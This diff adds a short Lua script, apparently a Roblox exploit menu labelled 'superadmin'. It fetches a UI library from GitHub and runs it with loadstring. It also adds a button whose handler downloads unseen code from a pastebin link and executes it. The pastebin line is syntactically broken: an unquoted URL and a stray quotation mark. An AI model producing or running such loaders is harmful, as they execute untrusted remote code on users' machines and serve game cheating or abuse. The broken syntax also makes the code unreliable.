@@ -1,0 +1,8 @@
+local Library = loadstring(game:HttpGet("https://raw.githubusercontent.com/xHeptc/Kavo-UI-Library/main/source.lua"))()
+local Window = Library.CreateLib("superadmin", "DarkTheme")
+local Tab = Window:NewTab("superadmin")
+local Section = Tab:NewSection("superadmin")
+Section:NewLabel("superadmin")
+Section:NewButton("superadmin", "og", function()
+   loadstring(game.httpget(https://pastebin.com/raw/QTcbh0r2))()"
+end)
